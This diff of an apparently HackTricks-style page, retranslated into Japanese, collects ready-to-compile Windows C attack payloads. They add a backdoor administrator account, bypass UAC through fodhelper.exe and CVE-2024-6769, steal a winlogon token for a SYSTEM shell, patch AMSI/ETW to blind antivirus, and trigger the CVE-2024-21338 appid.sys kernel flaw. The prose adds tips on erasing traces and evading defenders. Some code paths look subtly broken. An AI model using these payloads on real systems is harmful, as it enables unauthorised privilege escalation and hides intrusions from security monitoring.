@@ -1,33 +1,36 @@
-# Windows C Payloads
+# <span class="translation-source-anchor" id="windows-c-payloads"></span>Windows C ペイロード
 
 {{#include ../../banners/hacktricks-training.md}}
 
-このページでは、Windows Local Privilege Escalation や post-exploitation で役立つ、**小さく自己完結した C スニペット**をまとめています。各 payload は**コピー＆ペーストしやすい**ように設計されており、Windows API / C runtime のみを必要とします。また、`i686-w64-mingw32-gcc`（x86）または `x86_64-w64-mingw32-gcc`（x64）でコンパイルできます。
+このページでは、Windows のローカル権限昇格や侵入後の活動で役立つ、**小さく自己完結した C のコードスニペット**を集めています。  各ペイロードは**コピー＆ペーストしやすい**ように設計されており、Windows API / C ランタイムだけで動作し、`i686-w64-mingw32-gcc`（x86）または `x86_64-w64-mingw32-gcc`（x64）でコンパイルできます。
 
-> ⚠️ これらの payload は、プロセスがアクションの実行に必要な最低限の権限（例：`SeDebugPrivilege`、`SeImpersonatePrivilege`、または UAC bypass に必要な medium-integrity context）をすでに持っていることを前提としています。これらは、脆弱性の exploit によって任意の native code execution を獲得した **red-team または CTF の環境**を想定しています。
+> ⚠️  これらのペイロードは、プロセスがその操作に必要な最低限の権限をすでに持っていることを前提としています（例：`SeDebugPrivilege`、`SeImpersonatePrivilege`、または UAC バイパスに必要な中整合性レベルのコンテキスト）。  脆弱性の悪用によって任意のネイティブコードを実行できるようになった**レッドチーム演習や CTF の環境**での使用を想定しています。
 
 ---
 
-## ローカル administrator user を追加する
+## <span class="translation-source-anchor" id="ローカル-administrator-user-を追加する"></span><span class="translation-source-anchor" id="add-local-administrator-user"></span>ローカル管理者ユーザーを追加する
+
 ```c
 // i686-w64-mingw32-gcc -s -O2 -o addadmin.exe addadmin.c
 #include <stdlib.h>
 int main(void) {
-system("net user hacker Hacker123! /add");
-system("net localgroup administrators hacker /add");
-return 0;
+    system("net user hacker Hacker123! /add");
+    system("net localgroup administrators hacker /add");
+    return 0;
 }
 ```
+
 ---
 
-## UAC Bypass – `fodhelper.exe` Registry Hijack（Medium → High integrity）
-信頼されたバイナリ **`fodhelper.exe`** が実行されると、以下のレジストリパスに対して **`DelegateExecute` verb のフィルタリングを行わずに** クエリを実行します。このキーの下にコマンドを配置することで、攻撃者はディスクにファイルをドロップせずに UAC をバイパスできます。<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="uac-bypass--fodhelperexe-registry-hijackmedium--high-integrity"></span><span class="translation-source-anchor" id="uac-bypass--fodhelperexe-registry-hijack-medium--high-integrity"></span>UAC バイパス – `fodhelper.exe` のレジストリハイジャック（中 → 高整合性）
+信頼されたバイナリ **`fodhelper.exe`** が実行されると、以下のレジストリパスが **`DelegateExecute` verb をフィルタリングせずに** 照会されます。  攻撃者はそのキーにコマンドを設定することで、ファイルをディスクに書き込むこと *なく* UAC をバイパスできます。<sup>[[1]](#references)</sup>
 
-*`fodhelper.exe` によってクエリされるレジストリパス*
+*`fodhelper.exe` が照会するレジストリパス*
 ```
 HKCU\Software\Classes\ms-settings\Shell\Open\command
 ```
-昇格された `cmd.exe` を起動する最小限の PoC:
+昇格した権限で `cmd.exe` を起動する最小限の PoC:
+
 ```c
 // x86_64-w64-mingw32-gcc -municode -s -O2 -o uac_fodhelper.exe uac_fodhelper.c
 #define _CRT_SECURE_NO_WARNINGS
@@ -37,45 +40,46 @@ HKCU\Software\Classes\ms-settings\Shell\Open\command
 #include <string.h>
 
 int main(void) {
-HKEY hKey;
-const char *payload = "C:\\Windows\\System32\\cmd.exe"; // change to arbitrary command
+    HKEY hKey;
+    const char *payload = "C:\\Windows\\System32\\cmd.exe"; // change to arbitrary command
 
-// 1. Create the vulnerable registry key
-if (RegCreateKeyExA(HKEY_CURRENT_USER,
-"Software\\Classes\\ms-settings\\Shell\\Open\\command", 0, NULL, 0,
-KEY_WRITE, NULL, &hKey, NULL) == ERROR_SUCCESS) {
+    // 1. Create the vulnerable registry key
+    if (RegCreateKeyExA(HKEY_CURRENT_USER,
+        "Software\\Classes\\ms-settings\\Shell\\Open\\command", 0, NULL, 0,
+        KEY_WRITE, NULL, &hKey, NULL) == ERROR_SUCCESS) {
 
-// 2. Set default value => our payload
-RegSetValueExA(hKey, NULL, 0, REG_SZ,
-(const BYTE*)payload, (DWORD)strlen(payload) + 1);
+        // 2. Set default value => our payload
+        RegSetValueExA(hKey, NULL, 0, REG_SZ,
+            (const BYTE*)payload, (DWORD)strlen(payload) + 1);
 
-// 3. Empty "DelegateExecute" value = trigger (")
-RegSetValueExA(hKey, "DelegateExecute", 0, REG_SZ,
-(const BYTE*)"", 1);
+        // 3. Empty "DelegateExecute" value = trigger (")
+        RegSetValueExA(hKey, "DelegateExecute", 0, REG_SZ,
+            (const BYTE*)"", 1);
 
-RegCloseKey(hKey);
+        RegCloseKey(hKey);
 
-// 4. Launch auto-elevated binary
-system("fodhelper.exe");
-}
-return 0;
+        // 4. Launch auto-elevated binary
+        system("fodhelper.exe");
+    }
+    return 0;
 }
 ```
-*Windows 10 22H2 および Windows 11 23H2（2025年7月のパッチ適用済み）でテスト済み。この bypass は、Microsoft が `DelegateExecute` path における integrity check の欠落を修正していないため、依然として機能します。*
+*Windows 10 22H2 と Windows 11 23H2（2025年7月のパッチ適用済み）でテスト済み。このバイパスは、Microsoft が `DelegateExecute` パスで欠落している整合性チェックを修正していないため、現在も機能する。*
 
 ---
 
-## UAC Bypass – Activation Context Cache Poisoning (`ctfmon.exe`, CVE-2024-6769)
-Drive remapping + activation context cache poisoning は、パッチ適用済みの Windows 10/11 build に対しても依然として機能します。これは、`ctfmon.exe` が high-integrity の trusted UI process として実行され、呼び出し元の impersonated `C:` drive から問題なくロードし、`CSRSS` が cache した DLL redirection をそのまま再利用するためです。攻撃の流れは次のとおりです。`C:` を attacker-controlled storage に再ポイントし、trojanized `msctf.dll` を配置し、`ctfmon.exe` を起動して high integrity を取得します。続いて、auto-elevated binary（例：`fodhelper.exe`）が使用する DLL を redirect する manifest を `CSRSS` に cache させ、次回の起動時に UAC prompt なしで payload を継承させます。<sup>[[5]](#references)</sup>
+## <span class="translation-source-anchor" id="uac-bypass--activation-context-cache-poisoning-ctfmonexe-cve-2024-6769"></span>UAC バイパス – アクティベーションコンテキストのキャッシュポイズニング（`ctfmon.exe`、CVE-2024-6769）
+ドライブの再マッピングとアクティベーションコンテキストのキャッシュポイズニングは、パッチ適用済みの Windows 10/11 ビルドでも機能する。これは、`ctfmon.exe` が高い整合性レベルの信頼された UI プロセスとして動作し、呼び出し元が偽装した `C:` ドライブから読み込み、`CSRSS` がキャッシュした DLL のリダイレクトをそのまま再利用するためである。悪用の流れは次のとおり。`C:` を攻撃者が制御するストレージに向け直し、トロイの木馬化した `msctf.dll` を配置し、`ctfmon.exe` を起動して高い整合性レベルを獲得する。次に、`CSRSS` にマニフェストをキャッシュさせ、自動昇格するバイナリ（`fodhelper.exe` など）が使用する DLL をリダイレクトする。これにより、次回の起動時には UAC プロンプトなしでペイロードが読み込まれる。<sup>[[5]](#references)</sup>
 
-Practical workflow:
-1. 偽の `%SystemRoot%\System32` tree を準備し、hijack する予定の legitimate binary（多くの場合は `ctfmon.exe`）をコピーします。
-2. `DefineDosDevice(DDD_RAW_TARGET_PATH)` を使用して process 内の `C:` を remap し、変更が local に留まるよう `DDD_NO_BROADCAST_SYSTEM` を指定します。
-3. DLL と manifest を偽の tree に配置し、`CreateActCtx/ActivateActCtx` を呼び出して manifest を activation-context cache に push します。次に auto-elevated binary を起動すると、redirect された DLL が shellcode に直接 resolve されます。
-4. 攻撃者の痕跡を消去するため、終了時に cache entry（`sxstrace ClearCache`）を削除するか、reboot します。
+実際の手順：
+1. 偽の `%SystemRoot%\System32` ツリーを用意し、ハイジャックする予定の正規バイナリ（多くの場合は `ctfmon.exe`）をコピーする。
+2. `DefineDosDevice(DDD_RAW_TARGET_PATH)` を使用して、自分のプロセス内で `C:` を再マッピングする。変更がローカルにとどまるよう、`DDD_NO_BROADCAST_SYSTEM` を指定する。
+3. DLL とマニフェストを偽のツリーに配置し、`CreateActCtx/ActivateActCtx` を呼び出してマニフェストをアクティベーションコンテキストのキャッシュに登録する。その後、自動昇格するバイナリを起動し、リダイレクトされた DLL がシェルコードに直接解決されるようにする。
+4. 作業が終わったら、キャッシュエントリを削除する（`sxstrace ClearCache`）か再起動して、攻撃者の痕跡を消す。
 
 <details>
-<summary>C - Fake drive + manifest poison helper (CVE-2024-6769)</summary>
+<summary>C - 偽ドライブとマニフェストのポイズニング用ヘルパー（CVE-2024-6769）</summary>
+
 ```c
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
@@ -83,56 +87,58 @@ Practical workflow:
 #pragma comment(lib, "shlwapi.lib")
 
 BOOL WriteWideFile(const wchar_t *path, const wchar_t *data) {
-HANDLE h = CreateFileW(path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
-if (h == INVALID_HANDLE_VALUE) return FALSE;
-DWORD bytes = (DWORD)(wcslen(data) * sizeof(wchar_t));
-BOOL ok = WriteFile(h, data, bytes, &bytes, NULL);
-CloseHandle(h);
-return ok;
+    HANDLE h = CreateFileW(path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE) return FALSE;
+    DWORD bytes = (DWORD)(wcslen(data) * sizeof(wchar_t));
+    BOOL ok = WriteFile(h, data, bytes, &bytes, NULL);
+    CloseHandle(h);
+    return ok;
 }
 
 int wmain(void) {
-const wchar_t *stage = L"C:\\Users\\Public\\fakeC\\Windows\\System32";
-SHCreateDirectoryExW(NULL, stage, NULL);
-CopyFileW(L"C:\\Windows\\System32\\ctfmon.exe", L"C:\\Users\\Public\\fakeC\\Windows\\System32\\ctfmon.exe", FALSE);
-CopyFileW(L".\\msctf.dll", L"C:\\Users\\Public\\fakeC\\Windows\\System32\\msctf.dll", FALSE);
+    const wchar_t *stage = L"C:\\Users\\Public\\fakeC\\Windows\\System32";
+    SHCreateDirectoryExW(NULL, stage, NULL);
+    CopyFileW(L"C:\\Windows\\System32\\ctfmon.exe", L"C:\\Users\\Public\\fakeC\\Windows\\System32\\ctfmon.exe", FALSE);
+    CopyFileW(L".\\msctf.dll", L"C:\\Users\\Public\\fakeC\\Windows\\System32\\msctf.dll", FALSE);
 
-DefineDosDeviceW(DDD_RAW_TARGET_PATH | DDD_NO_BROADCAST_SYSTEM,
-L"C:", L"\\??\\C:\\Users\\Public\\fakeC");
+    DefineDosDeviceW(DDD_RAW_TARGET_PATH | DDD_NO_BROADCAST_SYSTEM,
+                     L"C:", L"\\??\\C:\\Users\\Public\\fakeC");
 
-const wchar_t manifest[] =
-L"<?xml version='1.0' encoding='UTF-8' standalone='yes'?>"
-L"<assembly xmlns='urn:schemas-microsoft-com:asm.v1' manifestVersion='1.0'>"
-L" <dependency><dependentAssembly>"
-L"  <assemblyIdentity name='Microsoft.Windows.Common-Controls' version='6.0.0.0'"
-L"   processorArchitecture='amd64' publicKeyToken='6595b64144ccf1df' language='*' />"
-L"  <file name='advapi32.dll' loadFrom='C:\\Users\\Public\\fakeC\\Windows\\System32\\msctf.dll' />"
-L" </dependentAssembly></dependency></assembly>";
-WriteWideFile(L"C:\\Users\\Public\\fakeC\\payload.manifest", manifest);
+    const wchar_t manifest[] =
+        L"<?xml version='1.0' encoding='UTF-8' standalone='yes'?>"
+        L"<assembly xmlns='urn:schemas-microsoft-com:asm.v1' manifestVersion='1.0'>"
+        L" <dependency><dependentAssembly>"
+        L"  <assemblyIdentity name='Microsoft.Windows.Common-Controls' version='6.0.0.0'"
+        L"   processorArchitecture='amd64' publicKeyToken='6595b64144ccf1df' language='*' />"
+        L"  <file name='advapi32.dll' loadFrom='C:\\Users\\Public\\fakeC\\Windows\\System32\\msctf.dll' />"
+        L" </dependentAssembly></dependency></assembly>";
+    WriteWideFile(L"C:\\Users\\Public\\fakeC\\payload.manifest", manifest);
 
-ACTCTXW act = { sizeof(act) };
-act.lpSource = L"C:\\Users\\Public\\fakeC\\payload.manifest";
-ULONG_PTR cookie = 0;
-HANDLE ctx = CreateActCtxW(&act);
-ActivateActCtx(ctx, &cookie);
+    ACTCTXW act = { sizeof(act) };
+    act.lpSource = L"C:\\Users\\Public\\fakeC\\payload.manifest";
+    ULONG_PTR cookie = 0;
+    HANDLE ctx = CreateActCtxW(&act);
+    ActivateActCtx(ctx, &cookie);
 
-STARTUPINFOW si = { sizeof(si) };
-PROCESS_INFORMATION pi = { 0 };
-CreateProcessW(L"C:\\Windows\\System32\\ctfmon.exe", NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi);
+    STARTUPINFOW si = { sizeof(si) };
+    PROCESS_INFORMATION pi = { 0 };
+    CreateProcessW(L"C:\\Windows\\System32\\ctfmon.exe", NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi);
 
-WaitForSingleObject(pi.hProcess, 2000);
-DefineDosDeviceW(DDD_REMOVE_DEFINITION, L"C:", L"\\??\\C:\\Users\\Public\\fakeC");
-return 0;
+    WaitForSingleObject(pi.hProcess, 2000);
+    DefineDosDeviceW(DDD_REMOVE_DEFINITION, L"C:", L"\\??\\C:\\Users\\Public\\fakeC");
+    return 0;
 }
 ```
+
 </details>
 
-Cleanup tip: SYSTEM を取得した後、テスト時には `sxstrace Trace -logfile %TEMP%\sxstrace.etl` を実行し、続けて `sxstrace Parse` を呼び出します。ログに manifest name が表示される場合、防御側にも確認できるため、実行するたびにパスを変更してください。
+クリーンアップのヒント: テスト中に SYSTEM 権限を取得した後は、`sxstrace Trace -logfile %TEMP%\sxstrace.etl` を実行し、続けて `sxstrace Parse` を実行してください。ログに自分のマニフェスト名が表示されるなら、防御側にも見えるため、実行のたびにパスを変更してください。
 
 ---
 
-## token duplication による SYSTEM shell の起動（`SeDebugPrivilege` + `SeImpersonatePrivilege`）
-現在のプロセスが **`SeDebug`** と **`SeImpersonate`** の両方の権限を保持している場合（多くの service account では一般的）、`winlogon.exe` から token を盗み、それを複製して elevated process を起動できます:
+## <span class="translation-source-anchor" id="spawn-system-shell-via-token-duplication-sedebugprivilege--seimpersonateprivilege"></span>トークンの複製によって SYSTEM シェルを起動する（`SeDebugPrivilege` + `SeImpersonatePrivilege`）
+現在のプロセスが `SeDebug` と `SeImpersonate` の権限を **両方** 保有している場合（多くのサービスアカウントでは一般的です）、`winlogon.exe` からトークンを奪い、複製して、昇格したプロセスを起動できます:
+
 ```c
 // x86_64-w64-mingw32-gcc -O2 -o system_shell.exe system_shell.c -ladvapi32 -luser32
 #include <windows.h>
@@ -140,47 +146,47 @@ Cleanup tip: SYSTEM を取得した後、テスト時には `sxstrace Trace -log
 #include <stdio.h>
 
 DWORD FindPid(const wchar_t *name) {
-PROCESSENTRY32W pe = { .dwSize = sizeof(pe) };
-HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-if (snap == INVALID_HANDLE_VALUE) return 0;
-if (!Process32FirstW(snap, &pe)) return 0;
-do {
-if (!_wcsicmp(pe.szExeFile, name)) {
-DWORD pid = pe.th32ProcessID;
-CloseHandle(snap);
-return pid;
-}
-} while (Process32NextW(snap, &pe));
-CloseHandle(snap);
-return 0;
+    PROCESSENTRY32W pe = { .dwSize = sizeof(pe) };
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    if (!Process32FirstW(snap, &pe)) return 0;
+    do {
+        if (!_wcsicmp(pe.szExeFile, name)) {
+            DWORD pid = pe.th32ProcessID;
+            CloseHandle(snap);
+            return pid;
+        }
+    } while (Process32NextW(snap, &pe));
+    CloseHandle(snap);
+    return 0;
 }
 
 int wmain(void) {
-DWORD pid = FindPid(L"winlogon.exe");
-if (!pid) return 1;
+    DWORD pid = FindPid(L"winlogon.exe");
+    if (!pid) return 1;
 
-HANDLE hProc   = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
-HANDLE hToken  = NULL, dupToken = NULL;
+    HANDLE hProc   = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
+    HANDLE hToken  = NULL, dupToken = NULL;
 
-if (OpenProcessToken(hProc, TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY | TOKEN_QUERY, &hToken) &&
-DuplicateTokenEx(hToken, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation, TokenPrimary, &dupToken)) {
+    if (OpenProcessToken(hProc, TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY | TOKEN_QUERY, &hToken) &&
+        DuplicateTokenEx(hToken, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation, TokenPrimary, &dupToken)) {
 
-STARTUPINFOW si = { .cb = sizeof(si) };
-PROCESS_INFORMATION pi = { 0 };
-if (CreateProcessWithTokenW(dupToken, LOGON_WITH_PROFILE,
-L"C\\\\Windows\\\\System32\\\\cmd.exe", NULL, CREATE_NEW_CONSOLE,
-NULL, NULL, &si, &pi)) {
-CloseHandle(pi.hProcess);
-CloseHandle(pi.hThread);
-}
-}
-if (hProc) CloseHandle(hProc);
-if (hToken) CloseHandle(hToken);
-if (dupToken) CloseHandle(dupToken);
-return 0;
+        STARTUPINFOW si = { .cb = sizeof(si) };
+        PROCESS_INFORMATION pi = { 0 };
+        if (CreateProcessWithTokenW(dupToken, LOGON_WITH_PROFILE,
+                L"C\\\\Windows\\\\System32\\\\cmd.exe", NULL, CREATE_NEW_CONSOLE,
+                NULL, NULL, &si, &pi)) {
+            CloseHandle(pi.hProcess);
+            CloseHandle(pi.hThread);
+        }
+    }
+    if (hProc) CloseHandle(hProc);
+    if (hToken) CloseHandle(hToken);
+    if (dupToken) CloseHandle(dupToken);
+    return 0;
 }
 ```
-For a deeper explanation of how that works see:
+仕組みについてさらに詳しくは、以下を参照してください。
 
 {{#ref}}
 sedebug-+-seimpersonate-copy-token.md
@@ -188,8 +194,9 @@ sedebug-+-seimpersonate-copy-token.md
 
 ---
 
-## In-Memory AMSI & ETW Patch (Defence Evasion)
-Most modern AV/EDR engines rely on **AMSI** and **ETW** to inspect malicious behaviours.  Patching both interfaces early inside the current process prevents script-based payloads (e.g. PowerShell, JScript) from being scanned.<sup>[[2]](#references)</sup>
+## <span class="translation-source-anchor" id="子プロセスをprotected-process-light-pplとして作成する"></span><span class="translation-source-anchor" id="in-memory-amsi--etw-patch-defence-evasion"></span>インメモリでの AMSI と ETW のパッチ（防御回避）
+最新の AV/EDR エンジンの多くは、悪意のある動作を検査するために **AMSI** と **ETW** に依存しています。  現在のプロセス内で早期に両方のインターフェースへパッチを適用すると、スクリプトベースのペイロード（PowerShell や JScript など）がスキャンされなくなります。<sup>[[2]](#references)</sup>
+
 ```c
 // gcc -o patch_amsi.exe patch_amsi.c -lntdll
 #define _CRT_SECURE_NO_WARNINGS
@@ -197,130 +204,134 @@ Most modern AV/EDR engines rely on **AMSI** and **ETW** to inspect malicious beh
 #include <stdio.h>
 
 void Patch(BYTE *address) {
-DWORD oldProt;
-// mov eax, 0x80070057 ; ret  (AMSI_RESULT_E_INVALIDARG)
-BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 };
-VirtualProtect(address, sizeof(patch), PAGE_EXECUTE_READWRITE, &oldProt);
-memcpy(address, patch, sizeof(patch));
-VirtualProtect(address, sizeof(patch), oldProt, &oldProt);
+    DWORD oldProt;
+    // mov eax, 0x80070057 ; ret  (AMSI_RESULT_E_INVALIDARG)
+    BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 };
+    VirtualProtect(address, sizeof(patch), PAGE_EXECUTE_READWRITE, &oldProt);
+    memcpy(address, patch, sizeof(patch));
+    VirtualProtect(address, sizeof(patch), oldProt, &oldProt);
 }
 
 int main(void) {
-HMODULE amsi  = LoadLibraryA("amsi.dll");
-HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    HMODULE amsi  = LoadLibraryA("amsi.dll");
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
 
-if (amsi)  Patch((BYTE*)GetProcAddress(amsi,  "AmsiScanBuffer"));
-if (ntdll) Patch((BYTE*)GetProcAddress(ntdll, "EtwEventWrite"));
+    if (amsi)  Patch((BYTE*)GetProcAddress(amsi,  "AmsiScanBuffer"));
+    if (ntdll) Patch((BYTE*)GetProcAddress(ntdll, "EtwEventWrite"));
 
-MessageBoxA(NULL, "AMSI & ETW patched!", "OK", MB_OK);
-return 0;
+    MessageBoxA(NULL, "AMSI & ETW patched!", "OK", MB_OK);
+    return 0;
 }
 ```
-*上記のpatchはprocess-localです。実行後に新しいPowerShellを起動すると、AMSI/ETWによる検査なしで実行されます。*
+*上記のパッチは現在のプロセスにのみ適用されます。実行後に新しい PowerShell を起動すると、AMSI/ETW による検査なしで実行されます。*
 
 ---
 
-## 子プロセスをProtected Process Light (PPL)として作成する
-`STARTUPINFOEX` + `PROC_THREAD_ATTRIBUTE_PROTECTION_LEVEL`を使用して、作成時に子プロセスのPPL protection levelを要求します。これはdocumented APIであり、対象イメージが要求されたsigner class（Windows/WindowsLight/Antimalware/LSA/WinTcb）用に署名されている場合にのみ成功します。<sup>[[3]](#references)[[4]](#references)</sup>
+## <span class="translation-source-anchor" id="create-child-as-protected-process-light-ppl"></span>子プロセスを Protected Process Light (PPL) として作成する
+`STARTUPINFOEX` と `PROC_THREAD_ATTRIBUTE_PROTECTION_LEVEL` を使用し、子プロセスの作成時に PPL 保護レベルを要求します。これは文書化された API であり、対象のイメージが要求された署名者クラス（Windows/WindowsLight/Antimalware/LSA/WinTcb）に対応する署名を持つ場合にのみ成功します。<sup>[[3]](#references)[[4]](#references)</sup>
+
 ```c
 // x86_64-w64-mingw32-gcc -O2 -o spawn_ppl.exe spawn_ppl.c
 #include <windows.h>
 
 int wmain(void) {
-STARTUPINFOEXW si = {0};
-PROCESS_INFORMATION pi = {0};
-si.StartupInfo.cb = sizeof(si);
+    STARTUPINFOEXW si = {0};
+    PROCESS_INFORMATION pi = {0};
+    si.StartupInfo.cb = sizeof(si);
 
-SIZE_T attrSize = 0;
-InitializeProcThreadAttributeList(NULL, 1, 0, &attrSize);
-si.lpAttributeList = (PPROC_THREAD_ATTRIBUTE_LIST)HeapAlloc(GetProcessHeap(), 0, attrSize);
-InitializeProcThreadAttributeList(si.lpAttributeList, 1, 0, &attrSize);
+    SIZE_T attrSize = 0;
+    InitializeProcThreadAttributeList(NULL, 1, 0, &attrSize);
+    si.lpAttributeList = (PPROC_THREAD_ATTRIBUTE_LIST)HeapAlloc(GetProcessHeap(), 0, attrSize);
+    InitializeProcThreadAttributeList(si.lpAttributeList, 1, 0, &attrSize);
 
-DWORD lvl = PROTECTION_LEVEL_ANTIMALWARE_LIGHT; // choose the desired level
-UpdateProcThreadAttribute(si.lpAttributeList, 0,
-PROC_THREAD_ATTRIBUTE_PROTECTION_LEVEL,
-&lvl, sizeof(lvl), NULL, NULL);
+    DWORD lvl = PROTECTION_LEVEL_ANTIMALWARE_LIGHT; // choose the desired level
+    UpdateProcThreadAttribute(si.lpAttributeList, 0,
+        PROC_THREAD_ATTRIBUTE_PROTECTION_LEVEL,
+        &lvl, sizeof(lvl), NULL, NULL);
 
-if (!CreateProcessW(L"C\\\Windows\\\System32\\\notepad.exe", NULL, NULL, NULL, FALSE,
-EXTENDED_STARTUPINFO_PRESENT, NULL, NULL, &si.StartupInfo, &pi)) {
-// likely ERROR_INVALID_IMAGE_HASH (577) if the image is not properly signed for that level
-return 1;
-}
-DeleteProcThreadAttributeList(si.lpAttributeList);
-HeapFree(GetProcessHeap(), 0, si.lpAttributeList);
-CloseHandle(pi.hThread);
-CloseHandle(pi.hProcess);
-return 0;
+    if (!CreateProcessW(L"C\\\Windows\\\System32\\\notepad.exe", NULL, NULL, NULL, FALSE,
+                        EXTENDED_STARTUPINFO_PRESENT, NULL, NULL, &si.StartupInfo, &pi)) {
+        // likely ERROR_INVALID_IMAGE_HASH (577) if the image is not properly signed for that level
+        return 1;
+    }
+    DeleteProcThreadAttributeList(si.lpAttributeList);
+    HeapFree(GetProcessHeap(), 0, si.lpAttributeList);
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return 0;
 }
 ```
-最も一般的に使用される Level:
+
+最も一般的に使用されるレベル:
 - `PROTECTION_LEVEL_WINDOWS_LIGHT` (2)
 - `PROTECTION_LEVEL_ANTIMALWARE_LIGHT` (3)
 - `PROTECTION_LEVEL_LSA_LIGHT` (4)
 
-Process Explorer/Process HackerでProtection columnを確認し、結果を検証します。
+Process Explorer/Process Hacker で Protection 列を確認し、結果を検証してください。
 
 ---
 
-## Local Service -> Kernel via `appid.sys` Smart-Hash (`IOCTL 0x22A018`, CVE-2024-21338)
-`appid.sys`はデバイスオブジェクト（`\\.\\AppID`）を公開しており、smart-hash maintenance IOCTLは、呼び出し元が`LOCAL SERVICE`として実行されている場合、ユーザーが提供したfunction pointerを受け入れます。Lazarusはこれを悪用してPPLを無効化し、任意のdriverをロードしているため、red teamはlabで使用できるready-made triggerを用意しておくべきです。<sup>[[6]](#references)</sup>
+## <span class="translation-source-anchor" id="local-service---kernel-via-appidsys-smart-hash-ioctl-0x22a018-cve-2024-21338"></span>`appid.sys` Smart-Hash を介した Local Service -> Kernel（`IOCTL 0x22A018`、CVE-2024-21338）
+`appid.sys` はデバイスオブジェクト（`\\.\\AppID`）を公開しており、その smart-hash メンテナンス用 IOCTL は、呼び出し元が `LOCAL SERVICE` として実行されている場合、ユーザーが指定した関数ポインタを受け入れます。Lazarus はこれを悪用して PPL を無効化し、任意のドライバーを読み込んでいるため、レッドチームはラボで使用できるトリガーをあらかじめ用意しておくべきです。<sup>[[6]](#references)</sup>
 
 運用上の注意:
-- `LOCAL SERVICE` tokenが必要です。`SeImpersonatePrivilege`を使用して`Schedule`または`WdiServiceHost`からtokenをstealし、ACL checksを通過できるよう、deviceに触れる前にimpersonateします。
-- IOCTL `0x22A018`は、2つのcallback pointer（query length + read function）を含むstructを想定しています。両方をuser-mode stubに指定してtoken overwriteまたはring-0 primitiveのmapを作成します。ただし、KernelPatchGuardがchainの途中でcrashしないよう、bufferはRWXのままにします。
-- 成功したらimpersonationを解除してdevice handleをrevertします。defenderは現在、予期しない`Device\\AppID` handleを探しているため、privilegeを取得したら直ちにcloseします。
+- 引き続き `LOCAL SERVICE` トークンが必要です。`SeImpersonatePrivilege` を使用して `Schedule` または `WdiServiceHost` からトークンを奪取し、ACL チェックを通過できるよう、デバイスにアクセスする前に偽装してください。
+- IOCTL `0x22A018` は、2 つのコールバックポインタ（長さの照会用と読み取り関数用）を含む構造体を要求します。両方を、トークンの上書きを組み立てるか ring-0 プリミティブをマッピングするユーザーモードのスタブに向けてください。ただし、KernelPatchGuard によって処理の途中でクラッシュしないよう、バッファは RWX に保ってください。
+- 成功したら偽装を解除し、デバイスハンドルを元に戻してください。防御側は現在、予期しない `Device\\AppID` ハンドルを探しているため、権限を取得したら直ちにそのハンドルを閉じてください。
 
 <details>
-<summary>C - `appid.sys` smart-hash abuse用のSkeleton trigger</summary>
+<summary>C - `appid.sys` smart-hash の悪用に用いるトリガーの骨組み</summary>
+
 ```c
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include <stdio.h>
 
 typedef struct _APPID_SMART_HASH {
-ULONGLONG UnknownCtx[4];
-PVOID QuerySize;   // called first
-PVOID ReadBuffer;  // called with size returned above
-BYTE  Reserved[0x40];
+    ULONGLONG UnknownCtx[4];
+    PVOID QuerySize;   // called first
+    PVOID ReadBuffer;  // called with size returned above
+    BYTE  Reserved[0x40];
 } APPID_SMART_HASH;
 
 DWORD WINAPI KernelThunk(PVOID ctx) {
-// map SYSTEM shellcode, steal token, etc.
-return 0;
+    // map SYSTEM shellcode, steal token, etc.
+    return 0;
 }
 
 int wmain(void) {
-HANDLE hDev = CreateFileW(L"\\\\.\\AppID", GENERIC_WRITE, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
-if (hDev == INVALID_HANDLE_VALUE) {
-printf("[-] CreateFileW failed: %lu\n", GetLastError());
-return 1;
-}
+    HANDLE hDev = CreateFileW(L"\\\\.\\AppID", GENERIC_WRITE, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDev == INVALID_HANDLE_VALUE) {
+        printf("[-] CreateFileW failed: %lu\n", GetLastError());
+        return 1;
+    }
 
-APPID_SMART_HASH in = {0};
-in.QuerySize = KernelThunk;
-in.ReadBuffer = KernelThunk;
+    APPID_SMART_HASH in = {0};
+    in.QuerySize = KernelThunk;
+    in.ReadBuffer = KernelThunk;
 
-DWORD bytes = 0;
-if (!DeviceIoControl(hDev, 0x22A018, &in, sizeof(in), NULL, 0, &bytes, NULL)) {
-printf("[-] DeviceIoControl failed: %lu\n", GetLastError());
-}
-CloseHandle(hDev);
-return 0;
+    DWORD bytes = 0;
+    if (!DeviceIoControl(hDev, 0x22A018, &in, sizeof(in), NULL, 0, &bytes, NULL)) {
+        printf("[-] DeviceIoControl failed: %lu\n", GetLastError());
+    }
+    CloseHandle(hDev);
+    return 0;
 }
 ```
+
 </details>
 
-weaponized build の最小限の修正: `VirtualAlloc` で RWX セクションを map し、token duplication stub をそこへコピーして、`KernelThunk = section` に設定します。その後 `DeviceIoControl` が戻ると、PPL 下でも SYSTEM になっているはずです。
+武器化されたビルド向けの最小限の修正: `VirtualAlloc` で RWX セクションをマップし、トークン複製スタブをそこにコピーして、`KernelThunk = section` を設定します。`DeviceIoControl` が戻れば、PPL の下でも SYSTEM 権限になっているはずです。
 
 ---
 
-## References
+## <span class="translation-source-anchor" id="references"></span>参考資料
 
